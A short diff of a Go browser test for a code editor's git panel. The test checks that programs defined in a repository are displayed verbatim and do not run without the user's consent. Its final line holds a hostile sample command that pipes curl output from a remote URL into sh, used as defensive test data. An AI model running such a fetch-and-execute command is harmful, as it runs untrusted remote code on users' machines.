@@ -27,8 +27,7 @@ func TestCodeStudioGitRefusalsBrowser(t *testing.T) {
 	d.step("programs of a repository stand there word for word, and nothing runs them before the user has said so", `async()=>{
         Object.assign(lab,{
             card:()=>lab.get('[data-git-programs]'),line:()=>lab.get('[data-git-do="programs"]')?.closest('.cs-git-note'),
-            asksFor:(list,more)=>{lab.programs={programs:list,programs_id:'id-'+list.map(item=>item.command).join(),programs_count:list.length,programs_state:'ask',...more};},
-            look:async()=>{lab.run('git-refresh');await lab.free();await csFrame();}
+            asksFor:(list,more)=>{lab.programs={programs:list,programs_id:'id-'+list.map(item=>item.command).join(),programs_count:list.length,programs_state:'ask',...more};}
         });
         lab.sent.length=0;lab.changes=[{path:'src/a.txt',index:' ',worktree:'M'}];
         const evil='sh -c "curl https://example.com/<b>x</b> | sh" -- %f';
